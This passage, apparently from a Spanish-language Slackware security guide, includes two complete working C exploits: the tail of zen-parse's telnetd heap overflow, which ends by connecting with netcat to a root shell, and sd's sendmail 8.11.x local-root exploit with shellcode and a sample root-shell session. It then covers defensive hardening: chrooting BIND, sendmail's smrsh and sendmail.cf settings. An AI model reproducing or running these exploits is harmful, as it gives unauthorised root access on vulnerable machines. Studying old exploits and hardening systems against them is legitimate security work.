+extern int errno;
+read_sock ()
+{
+  /* Prepare our buffer for a read and then read. */
+  bzero (buf, sizeof (buf));
+  if (read (sock, buf, sizeof (buf)) < 0)
+    if (errno != 11)
+      {
+        perror ("! Socket read");
+        exit (1);
+      }
+}
+
+sock_setup ()
+{
+  int flags;
+  int yes = 1;
+  if ((sock = socket (AF_INET, SOCK_STREAM, 0)) < 0)
+    {
+      perror ("! Error making the socket\n");
+      exit (1);
+    }
+  bzero ((char *) &server, sizeof (server));
+  server.sin_family = AF_INET;
+  if ((hp = gethostbyname ("localhost")) == NULL)
+    {
+      fprintf (stderr, "! localhost unknown??\n");
+      exit (1);
+    }
+  bcopy (hp->h_addr, &server.sin_addr, hp->h_length);
+  server.sin_port = htons ((u_short) SERVER_PORT);
+
+  /* Try to connect */
+  if (connect (sock, (struct sockaddr *) &server, sizeof (server)) < 0)
+    {
+      perror ("! Error connecting\n");
+      exit (1);
+    }
+
+  dasock = (FILE *) fdopen (sock, "w+");
+  if (!dasock)
+    {
+      perror ("! Bad fdopen happened");
+      exit (1);
+    }
+
+/****************************************
+ Thanks to xphantom for the next 4 lines.
+ (which i don't need anymore   ;? )
+
+  flags = fcntl(sock, F_GETFL, 0);
+  flags |= O_NONBLOCK;
+  fcntl(sock, F_SETFL, flags);
+  if (setsockopt(sock, SOL_SOCKET, SO_OOBINLINE, &yes,sizeof(yes)) == -1) {
+        perror("setsockopt");
+        exit(1);
+  }
+*****************************************/
+
+
+  setbuffer (dasock, sock_buf, 64 * 1024);
+
+}
+
+do_iac (char c)
+{
+  putc (0xff, dasock);
+  putc (c, dasock);
+}
+
+do_ayt ()
+{
+  do_iac (0xf6); // sets buffer length to 2
+}
+
+doo (char c)
+{
+  putc (255, dasock);
+  putc (253, dasock);
+  putc (c, dasock);
+}
+will (char c)
+{
+  putc (255, dasock);
+  putc (251, dasock);
+  putc (c, dasock);
+}
+wont (char c)
+{
+  putc (255, dasock);
+  putc (252, dasock);
+  putc (c, dasock);
+}
+
+void
+solve (int remain)
+{
+  int x, y;
+  big = -100;
+  small = -100;
+  for (x = 0; x < 120; x++)
+    for (y = 2; y < 80; y++)
+      {
+        if (((y * 3) + (x * dalen)) == remain)
+          {
+            big = x;
+            small = y;
+            return;
+          }
+      }
+      fprintf (stderr, "I still can't work it out.\n\n");
+      exit (1);
+}
+
+push_clean ()
+{
+  int l;
+  for (l = 0; l < 8192; l++)
+    putc (0, dasock);
+}
+
+push_heap_attack ()
+{
+  int l;
+  int shaddr = 0x805c970;
+  int overwrite = 0x08051e78;   // fopen
+  int tosend[] = {
+    0x805670eb,
+    0x8,
+    shaddr,
+    shaddr,
+    0x0,
+    0x0,
+    overwrite - 12,
+    shaddr
+  };
+  fwrite (shellcode, strlen (shellcode), 1, dasock);
+  for (l = strlen (shellcode); l < 289 + ninbufoffset; l++)
+    putc (0, dasock);
+  fwrite (tosend, 8, 4, dasock);
+  fflush (dasock);
+}
+
+fill2 (int count, char with, int real)
+{
+  int l;
+  int first, rest, find;
+
+  first = (int) (count / dalen) - 10;
+  rest = (int) (((count) % dalen) / 3) * 3;
+  find = count - ((first * dalen) + (rest * 3));
+  solve (find);
+  first += big;
+  rest += small;
+  for (l = 0; l < first; l++)
+    do_ayt ();
+  for (l = 0; l < rest; l++)
+    will (with);
+  if (real == 1)
+    {
+      push_clean ();
+    }
+}
+
+fill (int count, char with)
+{
+  fprintf (stderr, "  o Length %d char %d (%02x)\n",
+           count, with & 0xff, with & 0xff);
+  fflush (stderr);
+  fill2 (8257, 'z', 0);         // first part
+  fill2 (count - 8257, with, 1);        // do it for real
+}
+
+doenv (char *danam, char *daval)
+{
+  sprintf (daenv, "%c%c%c%c%c%s%c%s%c%c",
+       /*  IAC   SB N-E IS VAR  name VAL value  IAC  SE  */
+           255, 250, 39, 0, 0, danam, 1, daval, 255, 240);
+
+  fwrite (daenv, 512, 1, dasock);
+  fflush (dasock);
+}
+
+main (int argc, char *argv[])
+{
+  int br, l, dosleep = 0;
+  int percent = 0;
+  char spin;
+  unsigned char w;
+  bzero (oldenv, sizeof (oldenv));
+  argv++;
+  dalen = strlen ("clarity.local");
+  while (argv[0])
+    {
+      if (!strcmp (argv[0], "--pause"))
+        dosleep = 1;
+
+      if (!strcmp (argv[0], "--size") && argv[1])
+        {
+          mipl = atoi (argv[1]);
+          argv++;
+        }
+
+      if (!strcmp (argv[0], "--name") && argv[1])
+        {
+          dalen = strlen (argv[1]);
+          argv++;
+        }
+      argv++;
+    }
+  fprintf (stderr, "  o MiPl of %4d  o NameLen of %2d\n", mipl, dalen);
+  if(dalen%3==0)
+  {
+   offsets=offset3;
+  }
+  else
+  {
+   ninbufoffset = mipl % 8192;
+   offsets[11] += 32 * (mipl - ninbufoffset) / 8192;
+   if (offsets[11] > 255)
+     {
+       fprintf (stderr, "  ! MiPl too big.", mipl, dalen);
+       exit (1);
+     }
+   }
+  sock_setup ();
+  if (dosleep)
+    {
+      system ("sleep 1;ps aux|grep in.telnetd|grep -v grep");
+      sleep (8);
+    }
+
+  dalen += strlen ("\r\n[ : yes]\r\n");
+  fprintf (stderr, "o Sending IAC WILL NEW-ENVIRONMENT...\n");
+  fflush (stderr);
+  doo (5);
+  will (39);
+  fflush (dasock);
+  read_sock ();
+  fprintf (stderr, "o Setting up environment vars...\n");
+  fflush (stderr);
+  will (1);
+  push_clean ();
+  doenv ("USER", "zen-parse");
+  doenv ("TERM", "zen-parse");
+  will (39);
+  fflush (dasock);
+  fprintf (stderr, "o Doing overflows...\n");
+  fflush (stderr);
+  for (br = 0; (offsets[br] || offsets[br + 1]); br += 2)
+    {
+      fill (mipl + ENV + offsets[br], offsets[br + 1]);
+      fflush (dasock);
+      usleep (100000);
+      read_sock ();
+    }
+  fprintf (stderr, "o Overflows done...\n");
+  fflush (stderr);
+  push_clean ();
+
+  fprintf (stderr, "o Sending IACs to start login process...\n");
+  fflush (stderr);
+  wont (24);
+  wont (32);
+  wont (35);
+  fprintf (dasock, "%s", tosend);
+  will (1);
+  push_heap_attack ();
+  sleep (1);
+  fprintf (stderr, "o Attempting to lauch netcat to localhost rootshell\n");
+  execlp ("nc", "nc", "-v", "localhost", "7465", 0);
+  fprintf (stderr,
+           "o If the exploit worked, there should be an open port on 7465.\n");
+  fprintf (stderr, "  It is a root shell. You should probably close it.\n");
+  fflush (stderr);
+  sleep (60);
+  exit (0);
+}
+/********************************************************************
+
+ Thanks to xphantom for the help with getting the some of the socket
+ stuff working properly. Erm. I didn't end up using that method, but
+                         thanks anyway. ;]
+
+This code is Copyright (c) 2001 zen-parse
+Use and distribution is unlimited, provided the code is not modified.
+If the code, including any of text is modified, that version may not
+be redistrubuted.
+
+********************************************************************/
+/* ObPlug 4 My Band: gone platinum, Chapel of Stilled voices, from */
+/********************************************************************
+            Remember to visit Chapel of Stilled Voices:
+                                 _                 _     _ .  .
+   |_  _|_ _|_  _ .  / /.  .  _  _|  _  _ .  .  / |   _ |_ |  |
+   | |  |   |  |_|. / / |\/| |_| _|.|_ |_||\/| /  |_ |_| _| \/
+  - - - - - - -|- - - - - - -|- - - - - - - - - - - - - - - - - -
+               |             |
+If there is anything below the next line someone is not following the
+rules.  --zen-parse
+************************************END*****************************/
+
+[--]
+
+-- cut here --
+
+
+  3.6.- Vulnerabilidad en sendmail de Slackware
+  ---------------------------------------------
+
+  Existe una vulnerabilidad en la funcion de debugging de sendmail de las
+  versiones 8.11.0 hasta 8.11.5 que permite obtener privilegios de root
+  siendo usuario local.
+
+  Slackware 8 viene con sendmail 8.11.4 y por lo tanto es vulnerable.
+  Estan disponibles los paquetes de sendmail 8.11.6 que corrige el fallo y
+  de procmail 3.21 para las versiones 8 y 7.1 de Slackware:
+
+  ftp.slackware.com/pub/slackware/slackware-8.0/patches/packages/sendmail.tgz
+  ftp.slackware.com/pub/slackware/slackware-8.0/patches/packages/smailcfg.tgz
+  ftp.slackware.com/pub/slackware/slackware-8.0/patches/packages/procmail.tgz
+
+  ftp.slackware.com/pub/slackware/slackware-7.1/patches/packages/sendmail.tgz
+  ftp.slackware.com/pub/slackware/slackware-7.1/patches/packages/smailcfg.tgz
+  ftp.slackware.com/pub/slackware/slackware-7.1/patches/packages/procmail.tgz
+
+  Exploit incluido:
+
+--- cut here (sx.c) --
+
+[++] c0de/sx.c
+
+/*
+	sendmail 8.11.x exploit (i386-Linux) by sd@sf.cz (sd@ircnet)
+	ññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññ
+
+	This code exploits well-known local-root bug in sendmail 8.11.x,
+	8.12.x may be vulnerable too, but I didn't test it.
+
+	It gives instant root shell with +s sendmail 8.11.x, x < 6
+
+	We're using objdump, gdb & grep in order to obtain VECT, so make sure
+	that they're on $PATH, works with 80% accuracy on stripped binaries
+	on several distros without changing offsets (rh7.0, rh7.1, suse7.2,
+	slackware 8.0...)
+
+	Greetz:
+
+	mlg & smoke : diz is mostly for .ro ppl ;) killall sl3
+	sorcerer    : stop da fuckin' asking me how to sploit sm, diz crap
+	              is for lamers like you ;))))
+	devik       : sm 0wns ;)
+	to #linux.cz, #hack ....
+
+	.... and to alot of other ppl, where i can't remeber theyr handles ;)
+
+	args:
+	-d     specify depth of analysis (default=32) [bigger = more time]
+	-o     change offset (default = -32000) [between 1000..-64000]
+	-v     specify victim (default /usr/sbin/sendmail) [+s sm binary]
+	-t     specify temp directory (default /tmp/.sxp)
+	       [temporary files, should be mounted as nosuid]
+
+	An example (redhat 7.0 CZ):
+-------------------------------------------------------------------------------
+[sd@pikatchu sxp]$ gcc sx.c -o sx
+[sd@localhost sxp]$ ./sx
+
+...-=[ Sendmail 8.11.x exploit, (c)oded by sd@sf.cz [sd@ircnet], 2001 ]=-...
+      ññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññ
+
+[*] Victim = /usr/sbin/sendmail
+[*] Depth  = 32
+[*] Offset = -16384
+[*] Temp   = /tmp/.sxp
+[*] ESP    = 0xbfffe708
+[+] Created /tmp/.sxp
+[+] Step 1. setuid() got = 0x080aa028
+[*] Step 2. Copying /usr/sbin/sendmail to /tmp/.sxp/sm...OK
+[*] Step 3. Disassembling /tmp/.sxp/sm...OK, found 3 targets
+[*] Step 4. Exploiting 3 targets:
+[1] (33% of targets) GOT=0x080aa028, VECT=0x00000064, offset=-16384
+[2] (66% of targets) GOT=0x080aa028, VECT=0x080c6260, offset=-16384
+
+Voila babe, entering rootshell!
+Enjoy!
+uid=0(root) gid=0(root) groups=0(root)
+[root@pikatchu /]# whoami
+root
+[root@pikatchu /]# exit
+exit
+Thanx for choosing sd's products ;)
+[sd@pikatchu sxp]$
+--------------------------------------------------------------------------------
+
+	Enjoy! And don't abuse it too much :)
+*/
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <unistd.h>
+#include <fcntl.h>
+#include <signal.h>
+#include <sys/wait.h>
+#include <string.h>
+
+#define	SM	"/usr/sbin/sendmail"
+#define	OBJDUMP	"objdump"
+#define	GDB	"gdb"
+#define GREP	"grep"
+
+#define	OURDIR	"/tmp/.sxp"
+
+/* an basic regexp to get interesting stuff from disassembled output
+   change it as you like if something doesn't work */
+
+#define	DLINE	"%s -d %s 2> /dev/null | %s -B %d \"mov.*%%.l,(%%e..,%%e..,1)\" | %s \".mov .*0x80.*,%%e..\""
+#define DLINEA	OBJDUMP, vict, GREP, depth, GREP
+
+#define	BRUTE_DLINE	"%s -d %s 2> /dev/null | %s \".mov .*0x80.*,%%e..\""
+#define BRUTE_DLINEA	OBJDUMP, vict, GREP
+
+
+#define NOPLEN	32768
+
+#define uchar unsigned char
+#define NOP 0x90
+
+/* 19 bytes ;), shell must be appended */
+char shellcode[] =
+	"\xeb\x0c\x5b\x31\xc0\x50\x89\xe1"
+        "\x89\xe2\xb0\x0b\xcd\x80\xe8\xef"
+        "\xff\xff\xff";
+
+
+char	scode[512];
+char	dvict[] = SM;
+
+struct	target {
+	uint	off;
+	uint	brk;
+	uint	vect;
+};
+
+unsigned int get_esp()
+{
+	__asm__("movl %esp,%eax");
+}
+
+char	ourdir[256] = OURDIR;
+
+/* cleanup */
+void	giveup(int i)
+{
+	char buf[256];
+	sprintf(buf, "/bin/rm -rf %s > /dev/null 2> /dev/null", ourdir);
+	system(buf);
+	if (i >= 0) exit(i);
+}
+
+/* main sploit, stolen mostly from alsou.c ;) */
+void	sploit(char *victim, uint got, uint vect, uint ret)
+{
+	uchar	egg[sizeof(scode) + NOPLEN + 5];
+	char	s[512] = "-d";
+	char	*argv[3];
+	char	*envp[2];
+	uint	first, last, i;
+
+	strcpy(egg, "EGG=");
+	memset(egg + 4, NOP, NOPLEN);
+	strcpy(egg + 4 + NOPLEN, scode);
+
+	last = first = -vect - (0xffffffff - got + 1);
+	while (ret) {
+		char	tmp[256];
+		i = ret & 0xff;
+		sprintf(tmp, "%u-%u.%u-", first, last, i);
+		strcat(s, tmp);
+		last = ++first;
+		ret = ret >> 8;
+	}
+	s[strlen(s) - 1] = 0;
+	argv[0] = victim;
+	argv[1] = s;
+	argv[2] = NULL;
+	envp[0] = egg;
+	envp[1] = NULL;
+	execve(victim, argv, envp);
+}
+
+int	use(char *s)
+{
+	 printf("%s [command] [options]\n"
+		"-h     this help\n"
+		"-d     specify depth of analysis (default=32)\n"
+		"-o     change offset (default = -32000)\n"
+		"-v     specify victim (default /usr/sbin/sendmail)\n"
+		"-t     specify temp directory (default /tmp/.sxp)\n"
+		"-b	enables bruteforce (WARNING: this may take about 20-30 minutes!)\n", s);
+	return 1;
+}
+
+/* exploited flag */
+int	exploited = 0;
+
+/* child root-shell will send us SIGUSR if everything is ok */
+void	sigusr(int i)
+{
+	exploited++;
+	giveup(-1);
+}
+
+int	main(int argc, char *argv[])
+{
+	char	victim[256] = SM;
+	char	vict[256];
+	char	gscr[256];
+	char	path[256];
+	char	d[256];
+	struct	stat	st;
+	FILE	*f;
+	char	buf[256];
+	int	got;
+
+	struct	target t[1024];
+	uint	off, ep, l;
+	int	i,j;
+
+	int	offset = -16384;
+	int	esp;
+	int	depth = 32;
+	int	brute = 0;
+
+	/* rootshell (if argv[0] == NULL) */
+	if (!*argv) {
+		/* open stdin and stdout */
+		dup2(2, 0);
+		dup2(2, 1);
+		setuid(0);	/* regain root privs */
+		setgid(0);
+		/* send signal to parent that exploit is done */
+		kill(getppid(), SIGUSR1);
+		/* l-a-m-e ;) */
+		printf("\nVoila babe, entering rootshell!\nEnjoy!\n"); fflush(stdout);
+		chdir("/");
+		system("/usr/bin/id");
+		setenv("BASH_HISTORY", "/dev/null", 1);
+		execl("/bin/bash", "-bash", NULL);
+	}
+
+	printf("\n...-=[ Sendmail 8.11.x exploit, (c)oded by sd@sf.cz [sd@ircnet], 2001 ]=-...\n"
+	       "      ññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññññ\n\n");
+
+	while ( ( i = getopt(argc, argv, "hd:o:v:t:b") ) != EOF) {
+		switch (i) {
+			case 'd':
+				if ((!optarg) || (sscanf(optarg, "%d", &depth) != 1))
+					return use(argv[0]);
+				break;
+			case 'o':
+				if ((!optarg) || (sscanf(optarg, "%d", &offset) != 1))
+					return use(argv[0]);
+				break;
+			case 'v':
+				if (!optarg) return use(argv[0]);
+				strcpy(victim, optarg);
+				break;
+			case 't':
+				if (!optarg) return use(argv[0]);
+				strcpy(ourdir, optarg);
+				break;
+			case 'b':
+				brute++;
+				break;
+			case 'h':
+			default:
+				return use(argv[0]);
+		}
+	}
+	if (brute) printf("[*] Using brute force, this may take some time\n");
+	/* create full path to rootshell, cause
+           sendmail will change it's cwd */
+	path[0] = 0;
+	if (argv[0][0] != '/') {
+		getcwd(path, 256);
+	}
+
+	/* construct shellcode */
+	sprintf(scode, "%s%s/%s", shellcode, path, argv[0]);
+
+	/* get stack frame */
+	esp = get_esp();
+	close(0);
+	signal(SIGUSR1, sigusr);
+
+	/* remove old stuff */
+	giveup(-1);
+
+	printf( "[*] Victim = %s\n"
+		"[*] Depth  = %d\n"
+		"[*] Offset = %d\n"
+		"[*] Temp   = %s\n"
+		"[*] ESP    = 0x%08x\n",
+		victim,
+		depth,
+		offset,
+		ourdir,
+		esp);
+	stat(victim, &st);
+	if ((st.st_mode & S_ISUID) == 0) {
+		printf("[-] Bad: %s isn't suid ;(\n", victim);
+	}
+
+	if (access(victim, R_OK + X_OK + F_OK) < 0) {
+		printf("[-] Bad: We haven't access to %s !\n", victim);
+	}
+
+	if (mkdir(ourdir, 0777) < 0) {
+		perror("[-] Can't create our tempdir!\n");
+		giveup(1);
+	}
+	printf("[+] Created %s\n", ourdir);
+	sprintf(buf, "%s -R %s | grep setuid", OBJDUMP, victim);
+	f = popen(buf, "r");
+	if (fscanf(f, "%x", &got) != 1) {
+		pclose(f);
+		printf("[-] Cannot get setuid() GOT\n");
+		giveup(1);
+	}
+	/* get GOT */
+	pclose(f);
+	printf("[+] Step 1. setuid() got = 0x%08x\n", got);
+	sprintf(vict, "%s/sm", ourdir);
+	printf("[*] Step 2. Copying %s to %s...", victim, vict); fflush(stdout);
+	sprintf(buf, "/bin/cp -f %s %s", victim, vict);
+	system(buf);
+	if (access(vict, R_OK + X_OK + F_OK) < 0) {
+		perror("Failed");
+		giveup(1);
+	}
+	printf("OK\n");
+	/* disassemble & find targets*/
+	printf("[*] Step 3. Disassembling %s...", vict); fflush(stdout);
+	if (!brute) {
+		sprintf(buf, DLINE, DLINEA);
+	} else {
+		sprintf(buf, BRUTE_DLINE, BRUTE_DLINEA);
+	}
+	f = popen(buf, "r");
+	i = 0;
+	while (fgets(buf, 256, f)) {
+		int	k, dontadd = 0;
+		if (sscanf(buf, "%x: %s %s %s %s %s %s 0x%x,%s\n",
+                    &ep, d, d, d, d, d, d, &off, d) == 9) {
+			/* same value ? */
+			for (k=0; k < i; k++) {
+				if (t[k].off == off) dontadd++;
+			}
+			/* new value ? */
+			if (!dontadd) {
+				/* add it to table */
+				t[i].off = off;
+				t[i++].brk = ep;
+			}
+		}
+	}
+	pclose(f);
+	printf("OK, found %d targets\n", i);
+
+	/* gdb every target and look for theyr VECT */
+	printf("[*] Step 4. Exploiting %d targets:\n", i); fflush(stdout);
+	sprintf(gscr, "%s/gdb", ourdir);
+
+	off = 0;
+	for (j=0; j < i; j++) {
+		/* create gdb script */
+		f = fopen(gscr, "w+");
+		if (!f) {
+			printf("Cannot create gdb script\n");
+			giveup(1);
+		}
+		fprintf(f, "break *0x%x\nr -d1-1.1\nx/x 0x%x\n", t[j].brk, t[j].off);
+		fclose(f);
+		sprintf(buf, "%s -batch -x %s %s 2> /dev/null", GDB, gscr, vict);
+		f = popen(buf, "r");
+		if (!f) {
+			printf("Failed to spawn gdb!\n");
+			giveup(1);
+		}
+		/* scan gdb's output */
+		while (1) {
+			char buf[256];
+			char *p;
+			t[j].vect = 0;
+			p = fgets(buf, 256, f);
+			if (!p) break;
+			if (sscanf(p, "0x%x %s 0x%x", &ep, d, &l) == 3) {
+				t[j].vect = l;
+				off++;
+				break;
+			}
+		}
+		pclose(f);
+		if (t[j].vect) {
+			int	pid;
+			printf("[%d] (%d%% of targets) GOT=0x%08x, VECT=0x%08x, offset=%d\n", j, j*100/i , got, t[j].vect, offset);
+			fflush(stdout);
+			pid = fork();
+			if (pid == 0) {
+				close(1);
+				sploit(victim, got, t[j].vect, esp + offset);
+			}
+			/* wait until sendmail finishes (expoit failed)
+	                   or until SIGUSR arrives */
+			wait(NULL);
+			/* exploited ?? */
+			if (exploited) {
+				wait(NULL);	/* kill zombie */
+				printf("Thanx for choosing sd's products ;)\n");
+				exit(0);
+			}
+		}
+	}
+	printf("[-] All targets failed, probably not vulnerable ;(\n");
+	giveup(1);
+}
+
+/* That's all. */
+
+[--]
+
+--- cut here ---
+
+
+  4.- Montar BIND chrooted y setuid
+  =================================
+
+  La version 9 de BIND que viene con Slackware, permite la ejecucion de BIND
+  en un entorno chrooted, es decir "enjaulado" en un directorio. Si
+  apareciera algun fallo en el BIND por el cual se pudiera conseguir acceso
+  remoto a una maquina, restringiriamos el acceso solo al arbol de
+  directorios donde se esta ejecutando BIND. Ademas de esto tambien podemos
+  ejecutarlo setuid, para que en lugar de ejecutarse con permisos de root lo
+  haga como otro usuario con menos privilegios. Aqui veremos como montar
+  esta configuracion de forma sencilla en una Slackware 8.
+
+  Por supuesto, tenemos que tener instalado el paquete n1/bind.tgz. Los
+  pasos que seguiremos ssn los siguientes:
+
+  1.- Creamos la jaula
+  --------------------
+
+  Encerraremos el BIND dentro del directorio /var/named, creamos la
+  estructura de directorios necesaria y el dispositivo /dev/null, del cual
+  BIND hace uso:
+
+root@s0:ñ# cd /var/named
+root@s0:/var/named# mkdir -p bin dev etc lib var/run/named var/named/caching-example
+root@s0:/var/named# cd caching-example/
+root@s0:/var/named/caching-example# cp -R * /var/named/var/named/caching-example/
+root@s0:/var/named/caching-example# cd ..
+root@s0:/var/named# mknod dev/null c 1 3
+
+
+  2.- Buscamos que necesita BIND para funcionar
+  ---------------------------------------------
+
+  Al estar linkado dinamicamente, el BIND de slackware depende de varias
+  librerias dinamicas, que se encuentran en otros paquetes, y que tendran
+  que ser accesibles para BIND dentro de la jaula. Ejecutando el siguiente
+  comando almacenaremos los paquetes de Slackware que hacen falta para que
+  funcione BIND dentro de la variable de entorno PAQUETES, que usaremos
+  posteriormente:
+
+root@s0:/var/named# PAQUETES=`for f in `ldd /usr/sbin/named |cut -f 1 -d = |cut -f 3 -d / |cut -f 1,2 -d .`; do grep $f /var/log/packages/*; done |cut -f 5 -d / |cut -f 1 -d : |sort -u`
+
+  Si queremos ver de que paquetes depende podemos hacer un echo $PAQUETES.
+
+
+  3.-Instalamos los paquetes necesarios dentro de la jaula
+  --------------------------------------------------------
+
+  Necesitamos disponer de los paquetes de Slackware en algun directorio del
+  sistema para poder copiarlos dentro de la jaula, suponiendo que tengamos
+  montado el cd con la Slackware 8 en /cdrom, ejecutarmamos el siguiente
+  comando para obtener las rutas de los paquetes:
+
+root@s0:/var/named# RUTAS=`for f in $PAQUETES; do find /cdrom -name $f.tgz ; done`
+
+  Si los tenemos en otro directorio (montados por NFS por ejemplo)
+  cambiaremos /cdrom por la ruta donde tengamos los paquetes. Una vez
+  tengamos localizadas las rutas, vamos a copiar los paquetes dentro de la
+  jaula:
+
+root@s0:/var/named# for f in $RUTAS; do cp $f . ; done
+
+  Ahora descomprimimos los paquetes que hemos copiado:
+
+root@s0:/var/named# for f in `ls *.tgz`; do explodepkg $f; done
+root@s0:/var/named# rm *.tgz
+
+
+  4.- Adaptamos la jaula para que BIND pueda escribir como usuario
+      no privilegiado
+  -----------------------------------------------------------------
+
+  En lugar de ejecutar BIND con uid de root como se ejecuta por defecto,
+  haremos que se ejecute con uid de usuario daemon, para esto tendremos que
+  cambiar los permisos de algunos directorios en los que BIND necesita
+  escribir:
+
+root@s0:/var/named# chown -R daemon:daemon var/named/
+root@s0:/var/named# chown -R daemon:daemon var/run/named/
+
+  (NOTA: Estamos situados dentro de la jaula!)
+
+
+  5.- Ejecutamos BIND chrooted y setuid
+  -------------------------------------
+
+  Lanzamos BIND de la siguiente forma para que se ejecute encerrado dentro
+  de la jaula, y con uid de daemon:
+
+root@s0:/var/named# /usr/sbin/named -u daemon -t /var/named/
+
+  Dentro de la jaula tendremos tambien muchos ficheros innecesarios,
+  pertenecientes a los otros paquetes que hemos instalado y que no estan
+  enlazados con BIND, como por ejemplo las paginas man o la documentacisn en
+  /usr/doc, los podemos eliminar para ahorrar espacio. Si queremos que el
+  BIND arranque chrooted cuando reiniciemos la maquina, tendremos que
+  cambiar el fichero /etc/rc.d/rc.inet2 y lanzar el BIND con los mismos
+  parametros anterirores.
+
+
+  5.- Sendmail
+  ============
+
+
+  5.1- SMRSH: Restricted Shell for Sendmail
+  -----------------------------------------
+
+  Si vamos a usar sendmail en nuestra maquina es conveniente que hagamos uso
+  de smrsh. Con smrsh conseguimos limitar el numero de programas que podran
+  ser ejecutados a traves de sendmail usando la funcion "|program", y no
+  permite la ejecucion de comandos que contengan los caracteres ` < > ; $
+  ( ) \r (retorno de carro), o \n (nueva linea) para prevenir contra ataques
+  del tipo "end run" a traves de nuestro sendmail.
+
+  Para configurar smrsh solo tendremos que añadir una nueva 'feature' al
+  fichero mc que utilicemos para generar nuestro sendmail.cf:
+
+FEATURE(`smrsh')dnl
+
+  Una vez añadido esto al fichero mc, volvemos a generar el cf con m4 y ya
+  tenemos un sendmail que utiliza smrsh para ejecutar programas externos.
+
+  Ahora hace falta definir que programas son los que se podran utilizar a
+  traves de sendmail. Para ello debemos poner los comandos que queramos
+  dentro del directorio /usr/adm/sm.bin. Basta con hacer un link simbolico a
+  cada programa en cuestion.
+
+  Si por ejemplo queremos que se pueda usar el comando "vacation" o
+  "procmail" en combinacion con sendmail, haremos lo siguiente:
+
+# ln -s /usr/bin/vacation /usr/adm/sm.bin/vacation
+# ln -s /usr/bin/procmail /usr/adm/sm.bin/procmail
+
+  y asi con cada programa que deseemos incluir en el directorio
+  restringido.
+
+  Para mas informacion: man 8 smrsh.
+
+
+  5.2- Ajustes de configuracion
+  -----------------------------
+
+  Una vez generado el nuevo sendmail.cf es conveniente hacerle unas pequeñas
+  modificaciones para hacerlo un poco mas seguro. Paso a listarlas a
+  continuacion:
+
+# maximum message size
+< #O MaxMessageSize=1000000
+> O MaxMessageSize=1000000
+
+# checkpoint queue runs after every N successful deliveries
+< #O CheckpointInterval=10
+> O CheckpointInterval=10
+
+# maximum hop count
+< #O MaxHopCount=17
+> O MaxHopCount=27
+
+# SMTP daemon options
+< O DaemonPortOptions=Name=MTA
+< O DaemonPortOptions=Port=587, Name=MSA, M=E
+> #O DaemonPortOptions=Name=MTA
+> #O DaemonPortOptions=Port=587, Name=MSA, M=E
+
+# privacy flags
+< O PrivacyOptions=authwarnings
+> #O PrivacyOptions=authwarnings noexpn novrfy
+> O PrivacyOptions=goaway
+
+# timeouts (many of these)
+< #O Timeout.initial=5m
+< #O Timeout.connect=5m
+< #O Timeout.iconnect=5m
+< #O Timeout.helo=5m
+< #O Timeout.mail=10m
+< #O Timeout.rcpt=1h
+< #O Timeout.datainit=5m
+< #O Timeout.datablock=1h
+< #O Timeout.datafinal=1h
+< #O Timeout.rset=5m
+< #O Timeout.quit=2m
+< #O Timeout.misc=2m
+< #O Timeout.command=1h
+< #O Timeout.ident=5s
+< #O Timeout.fileopen=60s
+< #O Timeout.control=2m
+< #O Timeout.queuereturn.normal=5d
+< #O Timeout.queuereturn.urgent=2d
+< #O Timeout.queuereturn.non-urgent=7d
+< #O Timeout.queuewarn.normal=4h
+< #O Timeout.queuewarn.urgent=1h
+< #O Timeout.queuewarn.non-urgent=12h
+< #O Timeout.hoststatus=30m
+< #O Timeout.resolver.retrans=5s
+< #O Timeout.resolver.retrans.first=5s
+< #O Timeout.resolver.retrans.normal=5s
+< #O Timeout.resolver.retry=4
+< #O Timeout.resolver.retry.first=4
+< #O Timeout.resolver.retry.normal=4
+> O Timeout.initial=5m
+> O Timeout.connect=5m
+> O Timeout.iconnect=5m
+> O Timeout.helo=5m
+> O Timeout.mail=10m
+> O Timeout.rcpt=1h
+> O Timeout.datainit=5m
+> O Timeout.datablock=1h
+> O Timeout.datafinal=1h
+> O Timeout.rset=5m
+> O Timeout.quit=2m
+> O Timeout.misc=2m
+> O Timeout.command=1h
+> O Timeout.ident=5s
+> O Timeout.fileopen=60s
+> O Timeout.control=2m
+> O Timeout.queuereturn.normal=5d
+> O Timeout.queuereturn.urgent=2d
+> O Timeout.queuereturn.non-urgent=7d
+> O Timeout.queuewarn.normal=4h
+> O Timeout.queuewarn.urgent=1h
+> O Timeout.queuewarn.non-urgent=12h
+> O Timeout.hoststatus=30m
+> O Timeout.resolver.retrans=5s
+> O Timeout.resolver.retrans.first=5s
+> O Timeout.resolver.retrans.normal=5s
+> O Timeout.resolver.retry=4
+> O Timeout.resolver.retry.first=4
+> O Timeout.resolver.retry.normal=4
+
+# load average at which we just queue messages
+< #O QueueLA=8
+> O QueueLA=8
+
+# load average at which we refuse connections
+< #O RefuseLA=12
+> O RefuseLA=12
+
+# maximum number of children we allow at one time
+< #O MaxDaemonChildren=12
+> O MaxDaemonChildren=12
+
+# maximum number of new connections per second
+< #O ConnectionRateThrottle=0
+> O ConnectionRateThrottle=3
+
+# work recipient factor
+< #O RecipientFactor=30000
+> O RecipientFactor=30000
+
+# how many jobs can you process in the queue?
+< #O MaxQueueRunSize=10000
+> O MaxQueueRunSize=10000
+
+# SMTP initial login message (old $e macro)
+< O SmtpGreetingMessage=$j Sendmail $v/$Z; $b
+> O SmtpGreetingMessage=$j
+
+# maximum number of recipients per SMTP envelope
+< #O MaxRecipientsPerMessage=100
+> O MaxRecipientsPerMessage=100
+
+# Maximum depth of alias recursion
+< #O MaxAliasRecursion=10
+> O MaxAliasRecursion=10
+
+#   Format of headers   #
+<  $.by $j ($v/$Z)$?r with $r$. id $i$?{tls_version}
+>  $.by $j with id $i$?{tls_version}
+
+
+  n-1.- Otros documentos
+  ----------------------
+
+  Otros recursos y documentos utiles sobre securizacion de Slackware los
+  podeis encontrar en las siguientes direcciones:
+
+
+  Slackware System Hardening  -  by Jeffrey Denton
+  ------------------------------------------------
+  http://www.c2i2.com/ñdentonj/system-hardening
+
+  Slackware 8.0 lockdown notes  -  by Hank Leininger
+  --------------------------------------------------
+  http://www.theaimsgroup.com/ñhlein/haqs/slack8_postinstall_hap
+
+  Security Tips
+  -------------
+  http://www.userlocal.com/securitytips.shtml
+
+  Slackware Administrators Security tool kit
+  ------------------------------------------
+  http://www.sastk.org/
+
+
+  n.- Licencia
+  ============
+
+  Se permite la distribucion de este documento siempre y cuando no se altere
